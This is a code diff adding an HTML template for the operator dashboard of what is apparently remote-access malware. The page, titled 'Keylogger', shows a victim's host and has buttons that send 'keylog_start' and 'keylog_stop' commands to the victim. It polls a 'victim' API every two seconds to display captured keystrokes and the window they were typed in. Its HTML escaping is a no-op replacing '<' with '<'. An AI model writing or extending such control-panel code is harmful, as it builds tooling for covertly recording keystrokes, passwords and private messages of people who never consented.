@@ -1,0 +1,31 @@
+{% extends "base.html" %}{% block title %}Keylogger{% endblock %}
+{% block body %}
+<div class="page-header"><h1 class="page-title">Keylogger</h1>
+  <p class="page-description">{{ v.host }}</p></div>
+<div class="toolbar mb-2">
+  <button class="btn btn-primary btn-sm" onclick="rpc('keylog_start')">Start</button>
+  <button class="btn btn-secondary btn-sm" onclick="rpc('keylog_stop')">Stop</button></div>
+<div class="card" id="kb">
+{% for k in keys %}<div class="log-line"><time>{{ k.window or '?' }}</time>{{ k.data }}</div>{% endfor %}
+</div>
+{% endblock %}
+{% block scripts %}<script>
+const VID = '{{ v.id }}';
+let since = 0;
+async function rpc(cmd, args) {
+  const r = await fetch('/dashboard/api/rpc/' + VID + '?cmd=' + cmd + '&args=' + encodeURIComponent(JSON.stringify(args || {})));
+  return r.json();
+}
+async function tick() {
+  const r = await (await fetch('/dashboard/api/victim/' + VID + '/live?since=' + since)).json();
+  for (const k of r.keys || []) {
+    since = Math.max(since, k.id);
+    const d = document.createElement('div');
+    d.className = 'log-line';
+    d.innerHTML = '<time>' + (k.window || '?') + '</time>' + k.data.replace(/</g, '<');
+    document.getElementById('kb').prepend(d);
+  }
+  setTimeout(tick, 2000);
+}
+tick();
+</script>{% endblock %}
